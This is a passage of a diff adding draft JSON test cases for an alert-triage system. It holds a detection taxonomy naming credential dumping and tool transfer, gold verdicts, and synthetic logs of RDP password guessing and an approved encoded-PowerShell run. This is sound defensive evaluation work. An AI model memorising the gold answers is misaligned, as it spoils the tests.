@@ -1,0 +1,2222 @@
+{
+ "status": "DRAFT_FOR_INDEPENDENT_REVIEW",
+ "revision": "v8",
+ "design_revision": "rev 4.8",
+ "role": "development / policy-validation cases (approved option A). NOT confirmatory held-out data: written together with the policies; D0 reproduces every expected verdict.",
+ "supersedes": "qwen_roles_drafts_v7.json (kept unchanged; v0-v6 also kept)",
+ "authored_by": "AI assistant (Claude), 2026-11-30; v8 reconciliation of D4's triage gold, 2026-12-22",
+ "use_restrictions": "never used for prompt, taxonomy or aggregation tuning",
+ "policy_versions": {
+  "provenance": "PROV-1.4",
+  "context": "CTX-1.5",
+  "aggregation": "AGG-2.4",
+  "compromise": "COMP-1.5",
+  "triage": "TRIAGE-2.4",
+  "deterministic_labeller": "DL-2.0",
+  "status": "proposed; not implemented; not frozen"
+ },
+ "taxonomy": {
+  "malicious_indicative": [
+   "brute_force_authentication",
+   "credential_dumping",
+   "obfuscated_command",
+   "command_interpreter_execution",
+   "ingress_tool_transfer",
+   "scheduled_task_persistence",
+   "local_account_creation",
+   "account_privilege_change",
+   "remote_service_lateral_movement",
+   "registry_run_key_persistence",
+   "service_creation",
+   "log_clearing_or_defense_impairment",
+   "signed_binary_proxy_execution",
+   "wmi_execution",
+   "malicious_document_execution",
+   "known_malicious_indicator"
+  ],
+  "benign_indicative": [
+   "trusted_signed_software",
+   "sanctioned_admin_activity",
+   "normal_user_activity"
+  ],
+  "non_committal": [
+   "unknown_behaviour",
+   "insufficient_information"
+  ]
+ },
+ "configmgr_sources_checked": [
+  "https://learn.microsoft.com/en-us/intune/configmgr/apps/deploy-use/create-deploy-scripts",
+  "https://learn.microsoft.com/en-us/intune/configmgr/core/plan-design/hierarchy/log-files"
+ ],
+ "address_convention": "RFC 5737 documentation ranges stand in for public internet addresses",
+ "assumptions_register": {
+  "v7draft02_configmgr_approved": {
+   "A1": "the Run Scripts launch form exposes the executed script content (here: -EncodedCommand in the Sysmon 1 command line)",
+   "A2": "CcmExec.exe is the parent process of the script host",
+   "A3": "the approved script content is genuinely exported (by the change requester) and attached to the change record CHG-2291 as ATT-1; Microsoft does not document that approvers can view or export script text",
+   "status": "scenario assumptions for a development case; NOT confirmed Microsoft ConfigMgr capabilities",
+   "hash_equality_scope": "equality of the two AEGIS-derived SHA-256 values establishes CONTENT EQUALITY between what ran and the attached text. It does not by itself establish that the approval process was authentic, that the attachment is what the approver reviewed, or that the ConfigMgr approval refers to that text"
+  }
+ },
+ "field_provenance_report": {
+  "v7draft02_configmgr_approved:1": {
+   "kind": "change_record",
+   "counts": {
+    "documented": 1,
+    "assumed": 1,
+    "aegis_derived": 0,
+    "synthetic_schema": 8
+   },
+   "assumed_fields": [
+    "mechanism_images"
+   ],
+   "aegis_derived_fields": []
+  },
+  "v7draft02_configmgr_approved:2": {
+   "kind": "configmgr_script_approval",
+   "counts": {
+    "documented": 4,
+    "assumed": 0,
+    "aegis_derived": 0,
+    "synthetic_schema": 0
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": []
+  },
+  "v7draft02_configmgr_approved:3": {
+   "kind": "agent_activity_log",
+   "counts": {
+    "documented": 0,
+    "assumed": 1,
+    "aegis_derived": 0,
+    "synthetic_schema": 0
+   },
+   "assumed_fields": [
+    "activity"
+   ],
+   "aegis_derived_fields": []
+  },
+  "v7draft02_configmgr_approved:6": {
+   "kind": "configmgr_script_status",
+   "counts": {
+    "documented": 3,
+    "assumed": 2,
+    "aegis_derived": 0,
+    "synthetic_schema": 0
+   },
+   "assumed_fields": [
+    "device",
+    "script_name"
+   ],
+   "aegis_derived_fields": []
+  },
+  "v7draft02_configmgr_approved:7": {
+   "kind": "approved_script_content",
+   "counts": {
+    "documented": 0,
+    "assumed": 2,
+    "aegis_derived": 1,
+    "synthetic_schema": 2
+   },
+   "assumed_fields": [
+    "configmgr_script_name",
+    "script_text"
+   ],
+   "aegis_derived_fields": [
+    "script_text_sha256_derived"
+   ]
+  },
+  "v7draft03_ps_insufficient:2": {
+   "kind": "telemetry_gap",
+   "counts": {
+    "documented": 0,
+    "assumed": 0,
+    "aegis_derived": 0,
+    "synthetic_schema": 4
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": []
+  },
+  "v7draft04_backup_agent_ti:1": {
+   "kind": "change_record",
+   "counts": {
+    "documented": 0,
+    "assumed": 0,
+    "aegis_derived": 0,
+    "synthetic_schema": 11
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": []
+  },
+  "v7draft04_backup_agent_ti:4": {
+   "kind": "threat_intel_match",
+   "counts": {
+    "documented": 0,
+    "assumed": 0,
+    "aegis_derived": 0,
+    "synthetic_schema": 16
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": []
+  },
+  "v7draft04_backup_agent_ti:5": {
+   "kind": "endpoint_reference",
+   "counts": {
+    "documented": 0,
+    "assumed": 0,
+    "aegis_derived": 1,
+    "synthetic_schema": 7
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": [
+    "document_sha256"
+   ]
+  },
+  "v7draft05_change_window_public_download:1": {
+   "kind": "change_record",
+   "counts": {
+    "documented": 0,
+    "assumed": 0,
+    "aegis_derived": 0,
+    "synthetic_schema": 8
+   },
+   "assumed_fields": [],
+   "aegis_derived_fields": []
+  }
+ },
+ "telemetry_field_register": {
+  "Microsoft-Windows-Security-Auditing|4625": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "LogonType": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "Status": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "SubStatus": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "WorkstationName": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "AuthenticationPackageName": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session"
+  },
+  "Microsoft-Windows-Security-Auditing|4624": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "LogonType": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "TargetLogonId": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "WorkstationName": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session"
+  },
+  "Microsoft-Windows-Security-Auditing|4672": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "SubjectLogonId": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session",
+   "PrivilegeList": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session"
+  },
+  "Microsoft-Windows-Security-Auditing|4688": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "SubjectLogonId": "security_event_field: Microsoft-documented field name of this Security event; not re-checked in this session"
+  },
+  "Microsoft-Windows-Sysmon|1": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "ProcessGuid": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)",
+   "ParentProcessGuid": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)",
+   "IntegrityLevel": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)",
+   "FileVersion": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)"
+  },
+  "Microsoft-Windows-Sysmon|3": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "ProcessGuid": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)",
+   "dest_hostname": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields); reverse-DNS host name, never used for matching"
+  },
+  "Microsoft-Windows-Sysmon|11": {
+   "EventRecordID": "windows_system_field: EventRecordID from the event's System element",
+   "ProcessGuid": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)",
+   "TargetFilename": "sysmon_field_unverified: name assumed from the `sysmon -s` schema; NOT verified (no Sysmon installed here; the Microsoft Sysmon page lists no fields)"
+  },
+  "WebProxy|None": {
+   "source_record_id": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "proxy_mode": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "method": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "url": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "status": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "bytes_received": "synthetic_schema: AEGIS normalised proxy record (not a product format)",
+   "content_type": "synthetic_schema: AEGIS normalised proxy record (not a product format)"
+  }
+ },
+ "telemetry_fields_forbidden": {
+  "Microsoft-Windows-Sysmon|1": [
+   "Publisher",
+   "Signature",
+   "SignatureStatus",
+   "Signed"
+  ],
+  "Microsoft-Windows-Security-Auditing|4688": [
+   "CommandLineTruncated"
+  ]
+ },
+ "summary": {
+  "gold": {
+   "v7draft01_bruteforce_success": {
+    "verdict": "malicious",
+    "compromise_assessment": "probable",
+    "triage_priority": "critical"
+   },
+   "v7draft02_configmgr_approved": {
+    "verdict": "benign",
+    "compromise_assessment": "none_observed",
+    "triage_priority": "low"
+   },
+   "v7draft03_ps_insufficient": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "high"
+   },
+   "v7draft04_backup_agent_ti": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "medium"
+   },
+   "v7draft05_change_window_public_download": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "high"
+   }
+  },
+  "verdict_label_sensitive_c4_vs_c1": [
+   "v7draft01_bruteforce_success"
+  ],
+  "d0_equals_gold": 5,
+  "c4_can_beat_d0": 0
+ },
+ "scenarios": [
+  {
+   "draft_id": "v7draft01_bruteforce_success",
+   "title": "External password guessing against an RDP-exposed server, then a successful logon of the same account",
+   "gold": {
+    "verdict": "malicious",
+    "compromise_assessment": "probable",
+    "triage_priority": "critical"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v7draft01_bruteforce_success:1",
+      "v7draft01_bruteforce_success:2",
+      "v7draft01_bruteforce_success:3",
+      "v7draft01_bruteforce_success:4",
+      "v7draft01_bruteforce_success:5",
+      "v7draft01_bruteforce_success:6",
+      "v7draft01_bruteforce_success:7",
+      "v7draft01_bruteforce_success:8",
+      "v7draft01_bruteforce_success:9",
+      "v7draft01_bruteforce_success:10",
+      "v7draft01_bruteforce_success:11",
+      "v7draft01_bruteforce_success:12"
+     ],
+     "behaviour_instance": "12 distinct authentication attempts (one key)",
+     "summary": "12x 4625 (LogonType 3, SubStatus 0xC000006A: wrong password, account exists) for backupadmin from 203.0.113.88, 110 s",
+     "expected_labels": [
+      "brute_force_authentication"
+     ],
+     "acceptable_labels": [
+      "brute_force_authentication"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "v7draft01_bruteforce_success:13"
+     ],
+     "behaviour_instance": "1 successful logon",
+     "summary": "4624 LogonType 10 logon success, same account and source",
+     "expected_labels": [
+      "insufficient_information"
+     ],
+     "acceptable_labels": [
+      "insufficient_information",
+      "normal_user_activity",
+      "unknown_behaviour",
+      "brute_force_authentication"
+     ],
+     "acceptable_labels_c3_c4": [
+      "insufficient_information",
+      "unknown_behaviour",
+      "brute_force_authentication"
+     ],
+     "incorrect_labels_note": "normal_user_activity is acceptable in C1/C2 (success seen alone) but not in C3/C4 (the summary states the failures). brute_force_authentication on G2 is unsupported and carries no weight."
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "v7draft01_bruteforce_success:14"
+     ],
+     "behaviour_instance": "privileges of the new logon session",
+     "summary": "4672 special privileges assigned to that logon session (same logon id)",
+     "expected_labels": [
+      "insufficient_information"
+     ],
+     "acceptable_labels": [
+      "insufficient_information",
+      "unknown_behaviour",
+      "normal_user_activity"
+     ],
+     "incorrect_labels_note": "account_privilege_change is wrong: 4672 records the privileges of an admin logon, not a change"
+    }
+   ],
+   "context_records": [],
+   "context_applicability": [],
+   "provenance": {
+    "event_record_identity": "(computer, channel, provider, EventRecordID); 14 distinct identities, 14 distinct raw hashes",
+    "auth_correlation_keys": "target host srv07 + source IP 203.0.113.88 + target account backupadmin",
+    "logon_type_note": "observed LogonTypes preserved (failures 3 under Network Level Authentication, success 10); LogonType is recorded but never a correlation key (D-18)"
+   },
+   "expected_indicators": [
+    {
+     "id": "P1",
+     "tier": "M-establishing pattern",
+     "refs": [
+      "v7draft01_bruteforce_success:1",
+      "v7draft01_bruteforce_success:2",
+      "v7draft01_bruteforce_success:3",
+      "v7draft01_bruteforce_success:4",
+      "v7draft01_bruteforce_success:5",
+      "v7draft01_bruteforce_success:6",
+      "v7draft01_bruteforce_success:7",
+      "v7draft01_bruteforce_success:8",
+      "v7draft01_bruteforce_success:9",
+      "v7draft01_bruteforce_success:10",
+      "v7draft01_bruteforce_success:11",
+      "v7draft01_bruteforce_success:12"
+     ],
+     "anchor": "G1 labelled brute_force_authentication",
+     "facts": "12 de-duplicated failures, one key, span 110 s (DC: >= 10 within 10 min)"
+    },
+    {
+     "id": "P1S",
+     "tier": "M-establishing pattern",
+     "refs": [
+      "v7draft01_bruteforce_success:13"
+     ],
+     "facts": "4624 same host + source + account, 110 s after the last failure (DC: <= 30 min)"
+    }
+   ],
+   "expected_red_flags": {},
+   "activity_states": {
+    "logon_success_after_guessing": true,
+    "post_logon_activity_observed": false
+   },
+   "aggregation_path": "AGG-2.4: P1S established (anchor on G1 + deterministic correlation); no context record -> V1 malicious.",
+   "compromise_path": "COMP-1.5: outcome element 'logon success after guessing' observed, no follow-on action -> probable.",
+   "triage_path": "TRIAGE-2.4 T1 critical: unexplained P1S; compromise probable.",
+   "evidence_for": [
+    {
+     "claim": "sustained password guessing against one existing account from one public source",
+     "refs": [
+      "v7draft01_bruteforce_success:1",
+      "v7draft01_bruteforce_success:2",
+      "v7draft01_bruteforce_success:3",
+      "v7draft01_bruteforce_success:4",
+      "v7draft01_bruteforce_success:5",
+      "v7draft01_bruteforce_success:6",
+      "v7draft01_bruteforce_success:7",
+      "v7draft01_bruteforce_success:8",
+      "v7draft01_bruteforce_success:9",
+      "v7draft01_bruteforce_success:10",
+      "v7draft01_bruteforce_success:11",
+      "v7draft01_bruteforce_success:12"
+     ],
+     "check": "12 failures, span 110 s, SubStatus 0xC000006A, source public (RFC 5737 stand-in)"
+    },
+    {
+     "claim": "the guessing source then authenticated successfully as that account",
+     "refs": [
+      "v7draft01_bruteforce_success:13"
+     ],
+     "check": "same host + source + account; 110 s after the last failure (02:11:50 -> 02:13:40)"
+    },
+    {
+     "claim": "the resulting session is privileged",
+     "refs": [
+      "v7draft01_bruteforce_success:14"
+     ],
+     "check": "SubjectLogonId == TargetLogonId 0x3E7A12"
+    }
+   ],
+   "evidence_against": [
+    {
+     "claim": "no post-logon activity is observed, so the compromise is probable, not confirmed",
+     "refs": [
+      "v7draft01_bruteforce_success:13",
+      "v7draft01_bruteforce_success:14"
+     ]
+    },
+    {
+     "claim": "the owner may have logged on from the same address (e.g. shared NAT) after a misconfigured client failed 12 times",
+     "refs": [
+      "v7draft01_bruteforce_success:13"
+     ]
+    }
+   ],
+   "telemetry_gaps": [
+    "no process-creation telemetry for srv07 after 02:13:40",
+    "no TerminalServices session events (21/24/25)",
+    "no firewall/VPN/NAT records identifying who uses 203.0.113.88",
+    "no confirmation from the account owner"
+   ],
+   "what_would_change": [
+    "post-logon indicator on a process of logon session 0x3E7A12 -> compromise confirmed",
+    "owner confirms the logon from a known address -> the success is explained; P1 attempted remains -> malicious, attempted, medium (D-2)",
+    "fewer than 10 de-duplicated failures in 10 min -> brute_force U only -> insufficient_evidence",
+    "an approved penetration test FULLY covering srv07, this source, account and window -> explained -> not malicious"
+   ],
+   "alternative_outcomes": {
+    "malicious": "selected",
+    "conflicting": "not reachable: no context record",
+    "insufficient_evidence": "only if G1 receives no supported brute_force_authentication label",
+    "benign": "not reachable: unexplained supported suspicious behaviour"
+   },
+   "label_sensitivity": {
+    "verdict_c4_vs_c1": "SENSITIVE",
+    "reachable_verdicts": [
+     "malicious",
+     "insufficient_evidence"
+    ],
+    "d0_labels": {
+     "G1": [
+      "brute_force_authentication"
+     ],
+     "G2": [
+      "unknown_behaviour"
+     ],
+     "G3": [
+      "unknown_behaviour"
+     ]
+    },
+    "d0_verdict": "malicious",
+    "d0_equals_gold": true,
+    "c4_can_beat_d0": false
+   },
+   "changes_from_v6": [
+    "dataset renamed (v7); events unchanged in content; gold unchanged (manual review row 3a)"
+   ],
+   "events": [
+    {
+     "event_uid": "v7draft01_bruteforce_success:1",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#1",
+     "timestamp": "2026-03-14T02:10:00Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880101,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:2",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#2",
+     "timestamp": "2026-03-14T02:10:10Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880102,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:3",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#3",
+     "timestamp": "2026-03-14T02:10:20Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880103,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:4",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#4",
+     "timestamp": "2026-03-14T02:10:30Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880104,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:5",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#5",
+     "timestamp": "2026-03-14T02:10:40Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880105,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:6",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#6",
+     "timestamp": "2026-03-14T02:10:50Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880106,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:7",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#7",
+     "timestamp": "2026-03-14T02:11:00Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880107,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:8",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#8",
+     "timestamp": "2026-03-14T02:11:10Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880108,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:9",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#9",
+     "timestamp": "2026-03-14T02:11:20Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880109,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:10",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#10",
+     "timestamp": "2026-03-14T02:11:30Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880110,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:11",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#11",
+     "timestamp": "2026-03-14T02:11:40Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880111,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:12",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#12",
+     "timestamp": "2026-03-14T02:11:50Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "EventRecordID": 880112,
+      "LogonType": 3,
+      "Status": "0xC000006D",
+      "SubStatus": "0xC000006A",
+      "WorkstationName": "DESKTOP-8F3K2LQ",
+      "AuthenticationPackageName": "NTLM"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:13",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#13",
+     "timestamp": "2026-03-14T02:13:40Z",
+     "event_id": 4624,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_success",
+     "metadata": {
+      "EventRecordID": 880113,
+      "LogonType": 10,
+      "TargetLogonId": "0x3E7A12",
+      "WorkstationName": "DESKTOP-8F3K2LQ"
+     }
+    },
+    {
+     "event_uid": "v7draft01_bruteforce_success:14",
+     "dataset": "v7draft01_bruteforce_success",
+     "record_ref": "v7draft01_bruteforce_success.jsonl#14",
+     "timestamp": "2026-03-14T02:13:41Z",
+     "event_id": 4672,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "privilege_assigned",
+     "metadata": {
+      "EventRecordID": 880114,
+      "SubjectLogonId": "0x3E7A12",
+      "PrivilegeList": "SeDebugPrivilege SeBackupPrivilege"
+     }
+    }
+   ],
+   "content_sha256": "837fb4416fbbd480d0c26f81473e5bead00039d74fbb4c15aa8ee1b9535ec8d7"
+  },
+  {
+   "draft_id": "v7draft02_configmgr_approved",
+   "title": "Approved ConfigMgr Run Scripts inventory script (encoded PowerShell with ExecutionPolicy Bypass under CcmExec)",
+   "gold": {
+    "verdict": "benign",
+    "compromise_assessment": "none_observed",
+    "triage_priority": "low"
+   },
+   "gold_conditionality": "benign rests on FULL coverage and is conditional on scenario assumptions A1, A2 and A3 (none is a documented ConfigMgr capability). A1 makes the executed content visible; A2 makes the mechanism match; A3 makes the attached export the genuinely approved text. If A1 fails the action dimension is not_observable -> PARTIAL; if A3 fails (no genuine export attached) the approved content is missing or untrustworthy -> DEFECTIVE; either way the verdict is not benign.",
+   "assumptions": {
+    "A1": "the Run Scripts launch form exposes the executed script content (here: -EncodedCommand in the Sysmon 1 command line)",
+    "A2": "CcmExec.exe is the parent process of the script host",
+    "A3": "the approved script content is genuinely exported (by the change requester) and attached to the change record CHG-2291 as ATT-1; Microsoft does not document that approvers can view or export script text",
+    "status": "scenario assumptions for a development case; NOT confirmed Microsoft ConfigMgr capabilities",
+    "hash_equality_scope": "equality of the two AEGIS-derived SHA-256 values establishes CONTENT EQUALITY between what ran and the attached text. It does not by itself establish that the approval process was authentic, that the attachment is what the approver reviewed, or that the ConfigMgr approval refers to that text"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v7draft02_configmgr_approved:4"
+     ],
+     "behaviour_instance": "process start of PowerShell (ProcessGuid ...1c00)",
+     "summary": "CcmExec -> powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand (decodes to Get-CimInstance Win32_Product)",
+     "expected_labels": [
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "obfuscated_command",
+      "command_interpreter_execution",
+      "sanctioned_admin_activity"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer / credential_dumping are unsupported"
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "v7draft02_configmgr_approved:5"
+     ],
+     "behaviour_instance": "CcmExec's own network flow to the internal site server",
+     "summary": "CcmExec -> internal site server 10.20.0.5:443",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity",
+      "trusted_signed_software",
+      "normal_user_activity",
+      "unknown_behaviour"
+     ]
+    }
+   ],
+   "context_records": [
+    {
+     "record": "X1",
+     "event_uids": [
+      "v7draft02_configmgr_approved:1"
+     ],
+     "kind": "change_record",
+     "facts": "approved change; SYSTEM; ccmexec.exe; approved action references attachment CHG-2291/ATT-1 and its derived hash"
+    },
+    {
+     "record": "X2",
+     "event_uids": [
+      "v7draft02_configmgr_approved:2"
+     ],
+     "kind": "configmgr_script_approval",
+     "facts": "a script NAMED Inventory-InstalledProducts is Approved by a non-author; no content identity"
+    },
+    {
+     "record": "X3",
+     "event_uids": [
+      "v7draft02_configmgr_approved:3"
+     ],
+     "kind": "agent_activity_log",
+     "facts": "Scripts.log records a script run on adm05 (no native fields asserted)"
+    },
+    {
+     "record": "X4",
+     "event_uids": [
+      "v7draft02_configmgr_approved:6"
+     ],
+     "kind": "configmgr_script_status",
+     "facts": "ClientOperationId 16777321, exit code 0; device and name columns assumed; not linkable to the process or content"
+    },
+    {
+     "record": "X5",
+     "event_uids": [
+      "v7draft02_configmgr_approved:7"
+     ],
+     "kind": "approved_script_content",
+     "facts": "the approved script text attached to CHG-2291 (export mechanism assumed) with its AEGIS-derived SHA-256"
+    }
+   ],
